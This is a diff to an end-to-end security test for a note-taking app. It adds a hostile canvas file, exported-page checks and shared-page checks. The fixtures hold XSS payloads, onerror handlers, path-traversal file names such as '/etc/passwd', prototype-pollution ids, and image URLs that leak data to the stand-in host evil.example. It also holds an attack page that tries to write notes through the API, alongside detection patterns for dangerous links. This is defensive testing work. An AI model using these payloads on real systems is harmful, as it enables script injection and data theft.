@@ -157,6 +157,26 @@ const CONVERSATION = {
 // an answer that tries to get text out through the address of a picture, once it is saved as a note
 const LEAKS = ['![x](http://evil.example/leak.png?secret)', '![x][r]\n\n[r]: http://evil.example/leak.png?ref', '<img src="http://evil.example/leak.png?html">', '```mermaid\nflowchart LR\n A@{ img: "http://evil.example/leak.png?diagram", w: 9, h: 9 }\n```', '$\\includegraphics{http://evil.example/leak.png?math}$']
 
+// a canvas from someone else: every field a stranger can write
+const card = (i, more) => ({ id: `${i}`, x: (i % 6) * 280, y: Math.floor(i / 6) * 220, width: 260, height: 200, ...more })
+const CANVAS = {
+  nodes: [
+    card(0, { type: 'text', text: MARKDOWN, color: `red;background:url(http://evil.example/leak.png)" onload="${JS}` }),
+    ...HTML.map((text, i) => card(i + 1, { type: 'text', text })),
+    ...URLS.map((url, i) => card(i + 6, { type: 'link', url })),
+    ...['attachments/a.html', 'attachments/a.svg', 'attachments/hostile.pdf', '../../etc/passwd', '/etc/passwd', `x"><img src=x onerror=${JS}>.png`, 'http://evil.example/leak.png', 'From disk.md', '.trash/Thrown away.md'].map((file, i) => card(i + 14, { type: 'file', file, subpath: IMG })),
+    card(23, { type: 'group', label: IMG, background: 'http://evil.example/leak.png', backgroundStyle: IMG }),
+    card(24, { type: 'constructor', text: IMG }),
+    card(25, { type: 'text', text: LEAKS.join('\n\n') }),
+    card(26, { type: 'text', text: FORMULAS.map((f) => `$${f}$`).join('\n\n') }),
+    { ...card(27, { type: 'text', text: 5 }), x: '1', width: 1e308, height: -5 },
+    { id: '__proto__', type: 'text', text: 'x', x: 0, y: 900, width: 200, height: 100 },
+    null,
+    7,
+  ],
+  edges: [{ id: 'e', fromNode: '0', toNode: '2', label: IMG, color: `"><script>${JS}</script>`, fromSide: IMG }, { id: IMG, fromNode: 'nobody', toNode: '__proto__' }, []],
+}
+
 // ---- harmless content that must keep working -------------------------------------------
 
 const GOOD = [
@@ -249,12 +269,20 @@ writeFileSync(join(dir, 'vault/attachments/a.html'), `<script>${JS};fetch('/api/
 writeFileSync(join(dir, 'vault/attachments/a.js'), JS)
 writeFileSync(join(dir, 'vault/attachments/hostile.pdf'), pdf(pdfString(HTML.join(' '))))
 writeFileSync(join(dir, 'vault/From disk.md'), MARKDOWN)
+writeFileSync(join(dir, 'vault/Hostile canvas.canvas'), JSON.stringify(CANVAS))
 mkdirSync(join(dir, 'vault/.trash'))
 writeFileSync(join(dir, 'vault/.trash/Thrown away.md'), MARKDOWN)
 mkdirSync(join(dir, 'vault/Templates'))
 writeFileSync(join(dir, 'vault/Templates/Hostile template.md'), `{{title}} {{date:[<img src=x onerror=${JS}>]}} ${JS}\n\n${MARKDOWN}`)
 const server = spawn(bin, [], {
   env: { ...process.env, PORT: String(port), SYNAPSE_LAN_PORT: String(port + 1), SYNAPSE_STATIC: join(root, 'frontend/dist'), SYNAPSE_VAULT: join(dir, 'vault'), SYNAPSE_CONFIG_DIR: join(dir, 'config'), SYNAPSE_MODEL: '', SYNAPSE_PASSWORD: '' },
+  stdio: ['ignore', 'ignore', 'inherit'],
+})
+// shared pages need a server with a password
+const PASSWORD = 'a long test password'
+mkdirSync(join(dir, 'shared'))
+const guarded = spawn(bin, [], {
+  env: { ...process.env, PORT: String(port + 3), SYNAPSE_LAN_PORT: String(port + 4), SYNAPSE_STATIC: join(root, 'frontend/dist'), SYNAPSE_VAULT: join(dir, 'shared'), SYNAPSE_CONFIG_DIR: join(dir, 'config2'), SYNAPSE_MODEL: '', SYNAPSE_PASSWORD: PASSWORD },
   stdio: ['ignore', 'ignore', 'inherit'],
 })
 let browser
@@ -307,7 +335,7 @@ try {
       xss: window.__xss,
       links: [...document.querySelectorAll('a[href], area[href], use[href], form[action]')].map((a) => a.getAttribute('href') ?? a.getAttribute('action')).filter((h) => /^[\s\u0000-\u0020]*(j\s*a\s*v\s*a\s*s\s*c\s*r\s*i\s*p\s*t|vbscript|data):/i.test(h)),
       handlers: [...document.querySelectorAll('*')].filter((e) => [...e.attributes].some((a) => /^on/i.test(a.name))).map((e) => e.outerHTML.slice(0, 120)),
-      elements: [...document.querySelectorAll('body script, iframe, object, embed, base, meta[http-equiv]')].map((e) => e.outerHTML.slice(0, 120)),
+      elements: [...document.querySelectorAll('body script, iframe:not([sandbox=""]), object, embed, base, meta[http-equiv]')].map((e) => e.outerHTML.slice(0, 120)),
     }))
     const bad = [found.xss && 'a script ran', ...found.links, ...found.handlers, ...found.elements].filter(Boolean)
     const unexpected = blocked.filter((b) => !harmless.test(b))
@@ -383,6 +411,110 @@ try {
   await inspect('note from a template')
   await call(`/notes/${blank}`, 'DELETE', {}).catch(() => {})
 
+  // a canvas
+  await page.goto(base)
+  const asked = requests.length
+  await page.locator('.tree-row', { hasText: 'Hostile canvas' }).click()
+  await page.waitForSelector('.cv-card')
+  await page.waitForTimeout(800)
+  await inspect('canvas, seen from afar')
+  for (let i = 0; i < 3; i++) await page.locator('.cv-tools [aria-label="Zoom in"]').click()
+  await page.waitForTimeout(2000)
+  check((await page.locator('.cv-card .cv-body').count()) > 5, 'the hostile canvas still shows its cards')
+  await inspect('canvas')
+  // pictures in the text of a card load like those in a note ("?…"), but not through any other field
+  const leaks = requests.slice(asked).filter((u) => u.startsWith('http://evil.example') && !u.includes('?'))
+  check(!leaks.length, `colours, files and backgrounds of a canvas ask no other website${leaks.length ? ': ' + leaks.join(' ') : ''}`)
+  const popups = []
+  context.on('page', (p) => popups.push(p.url()))
+  for (const c of await page.locator('.cv-card').all()) await c.dblclick({ timeout: 300, noWaitAfter: true, position: { x: 30, y: 12 } }).catch(() => {}).then(() => page.keyboard.press('Escape'))
+  await inspect('cards of the canvas opened')
+  check(!popups.some((u) => /^(javascript|vbscript|data):/i.test(u)), 'cards open no dangerous address')
+
+  // notes saved as a page: the file has to be safe without the app and its policy
+  const { unzipSync, strFromU8 } = require('fflate')
+  const pages = {}
+  await page.goto(base)
+  await page.waitForSelector('.tree-row')
+  for (const title of [...Object.keys(NOTES), 'Raw', IMG]) {
+    await (title === IMG ? page.locator('.tree-row', { hasText: 'Needle <img' }).first().click() : open(title))
+    await page.locator('.note-top button[title="Publish"]').click()
+    await page.waitForSelector('.pub-preview iframe', { timeout: 20000 })
+    await page.waitForTimeout(300)
+    await inspect(`preview of the page for "${title.slice(0, 20)}"`)
+    const name = title.slice(0, 20)
+    const [file] = await Promise.all([page.waitForEvent('download'), page.locator('.pub-side .btn.primary').click()])
+    pages[name] = readFileSync(await file.path(), 'utf8')
+    if (title === 'Blocks') {
+      await page.locator('.pub-ways button', { hasText: 'Website' }).click()
+      await page.waitForSelector('.pub-preview iframe', { timeout: 20000 })
+      const [zip] = await Promise.all([page.waitForEvent('download'), page.locator('.pub-side .btn.primary').click()])
+      const files = unzipSync(readFileSync(await zip.path()))
+      check(Object.keys(files).every((f) => /^[\w.-]+$/.test(f) && !f.includes('..')), 'the names in the ZIP file are plain')
+      for (const f in files) if (f.endsWith('.html')) pages[`website/${f}`] = strFromU8(files[f])
+    }
+    await page.keyboard.press('Escape')
+  }
+  const reader = await browser.newContext({ bypassCSP: true, viewport: { width: 390, height: 800 } })
+  const inspectPage = async (view, where) => {
+    const bad = await view.evaluate(() => [
+      ...(window.__xss ? ['a script ran'] : []),
+      ...[...document.querySelectorAll('script, iframe, object, embed, base, form, link, video, audio, foreignObject script, meta[http-equiv=refresh]')].map((e) => e.outerHTML.slice(0, 120)),
+      ...[...document.querySelectorAll('*')].flatMap((e) => [...e.attributes].filter((a) => /^on/i.test(a.name) || (/^(xlink:)?(href|src|action)$/i.test(a.name) && !/^(https?:|mailto:|tel:|#|[\w-]+\.html|data:image\/)/i.test(a.value))).map((a) => `${a.name}=${a.value.slice(0, 80)}`)),
+    ])
+    check(!bad.length, `${where}${bad.length ? ': ' + bad.join(' | ') : ''}`)
+  }
+  for (const [name, html] of Object.entries(pages)) {
+    const view = await reader.newPage()
+    const outside = []
+    view.on('request', (r) => /^https?:|^file:/.test(r.url()) && outside.push(r.url()))
+    view.on('dialog', (d) => (problems.push(`dialog: ${d.message()}`), d.dismiss()))
+    const at = join(dir, 'page.html')
+    writeFileSync(at, html)
+    await view.goto(`file://${at}`)
+    for (const d of await view.locator('details > summary').all()) await d.click({ timeout: 300 }).catch(() => {})
+    await view.waitForTimeout(200)
+    await inspectPage(view, `saved page "${name}"`)
+    check(outside.length === 1, `saved page "${name}" loads nothing from elsewhere${outside.length === 1 ? '' : ': ' + outside.slice(1).join(' ')}`)
+    check(!html.includes(dir), `saved page "${name}" names no folder`)
+    await view.close()
+  }
+
+  // shared pages: even a page made to attack must not reach the notes of the person who opens it
+  const shared = `http://127.0.0.1:${port + 3}`
+  const login = await fetch(`${shared}/api/auth/login`, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ password: PASSWORD }) })
+  check(login.ok, 'signed in to the server with a password')
+  const cookie = login.headers.get('set-cookie').split(';')[0]
+  const ask = async (path, method, body) => {
+    const r = await fetch(`${shared}/api${path}`, { method, headers: { 'Content-Type': 'application/json', cookie }, body: JSON.stringify(body) })
+    if (!r.ok) throw new Error(`${path}: ${r.status} ${await r.text()}`)
+    return r.json()
+  }
+  const note = await ask('/notes', 'POST', { title: 'Shared', markdown: 'x' })
+  await ask('/shares', 'PUT', { enabled: true })
+  const attack = `<!doctype html><title>x</title><body>${HTML.join('')}<script>${JS};fetch('/api/notes',{method:'POST',body:'{"title":"written by a page"}'})</script><img src="/uploads/x.png"><img src="http://evil.example/leak.png"><form action="/api/notes" method="post"><button id="send">x</button></form><iframe src="/"></iframe>`
+  // the owner, signed in, opens the page: the worst case
+  const owner = await browser.newContext({ bypassCSP: false })
+  await owner.addCookies([{ name: cookie.split('=')[0], value: cookie.slice(cookie.indexOf('=') + 1), url: shared }])
+  for (const [name, html] of Object.entries({ attack, Raw: pages.Raw, Diagrams: pages.Diagrams })) {
+    const { path } = await ask('/shares', 'POST', { note_id: note.id, title: name, html, version: 0 })
+    const view = await owner.newPage()
+    const asked = []
+    view.on('request', (r) => /^https?:/.test(r.url()) && asked.push(r.url()))
+    const answer = await view.goto(shared + path)
+    check(answer.status() === 200, `shared page "${name}" opens`)
+    await view.locator('#send').click({ timeout: 500, noWaitAfter: true }).catch(() => {})
+    await view.waitForTimeout(400)
+    check(!(await view.evaluate(() => window.__xss)), `shared page "${name}" runs nothing`)
+    if (name !== 'attack') check(asked.length === 1, `shared page "${name}" loads nothing else`)
+    check(view.url() === shared + path, `shared page "${name}" sends nothing and leads nowhere`)
+    await view.close()
+  }
+  const kept = await fetch(`${shared}/api/tree`, { headers: { cookie } }).then((r) => r.json())
+  check(kept.notes.length === 1, 'shared pages cannot write notes')
+  check((await fetch(`${shared}/api/tree`)).status === 401, 'without the password there are still no notes')
+  check(guarded.exitCode === null, 'the server with the shared pages is still running')
+
   // questions to notes and PDFs
   await page.goto(base)
   await page.locator('.nav-item', { hasText: 'Ask' }).click()
@@ -399,7 +531,7 @@ try {
   await inspect('PDF viewer')
 
   // taking over the highlights of another program, a comment, a card written by the AI
-  const asked = requests.length
+  const askedByPdf = requests.length
   await page.locator('.pdf-notice .btn', { hasText: 'Take over' }).click()
   await page.locator('[aria-label="Contents and highlights"]').click()
   await page.locator('.pdf-tabs button', { hasText: 'Contents' }).click()
@@ -421,7 +553,7 @@ try {
   await page.waitForTimeout(800)
   check((await page.locator('.ProseMirror').innerText()).includes('Question <img'), 'the card is in the note with the highlights')
   await inspect('note with the highlights')
-  check(!requests.slice(asked).some((u) => u.includes('evil.example')), 'a PDF and its cards ask no other website for anything')
+  check(!requests.slice(askedByPdf).some((u) => u.includes('evil.example')), 'a PDF and its cards ask no other website for anything')
   for (const title of ['PDF links', 'PDF paths']) {
     await open(title)
     const links = await page.locator('.ProseMirror a').count()
@@ -537,8 +669,10 @@ try {
 } finally {
   await browser?.close()
   outside.close()
-  server.kill()
-  await new Promise((r) => (server.exitCode !== null ? r() : server.once('exit', r)))
+  for (const s of [server, guarded]) {
+    s.kill()
+    await new Promise((r) => (s.exitCode !== null ? r() : s.once('exit', r)))
+  }
   rmSync(dir, { recursive: true, force: true })
 }
 if (problems.length) {
